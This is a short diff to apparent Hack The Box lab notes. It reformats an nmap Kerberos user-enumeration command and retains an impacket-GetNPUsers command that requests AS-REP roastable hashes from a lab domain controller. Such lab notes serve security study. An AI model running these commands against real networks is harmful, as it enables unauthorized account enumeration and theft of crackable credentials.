@@ -1,7 +1,10 @@
 
 
 
-nmap -p 88 --script krb5-enum-users --script-args krb5-enum-users.realm='EGOTISTICAL-BANK.LOCAL' 10.10.10.175
+# Walkthrough
+
+## Enumerate users
+`nmap -p 88 --script krb5-enum-users --script-args krb5-enum-users.realm='domain.com' 10.10.10.179`
 
 
 impacket-GetNPUsers htb.local/ -dc-ip 10.10.10.161 -request
